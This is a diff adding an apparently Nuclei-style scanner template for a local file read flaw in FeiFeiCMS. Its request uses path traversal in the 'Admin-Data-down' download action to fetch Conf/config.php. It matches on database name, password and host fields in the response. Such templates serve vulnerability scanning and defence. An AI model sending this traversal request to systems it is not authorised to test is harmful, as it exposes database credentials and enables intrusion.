@@ -1,0 +1,33 @@
+id: feifeicms-lfr
+info:
+  name: 'feifeicms-lfr'
+  author: xlens
+  severity: medium
+  reference:
+  - https://www.cnblogs.com/jinqi520/p/10202615.html
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?s=Admin-Data-down&id=../../Conf/config.php'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    words:
+    - <?php
+  - type: word
+    part: body
+    words:
+    - db_name
+  - type: word
+    part: body
+    words:
+    - db_pwd
+  - type: word
+    part: body
+    words:
+    - db_host
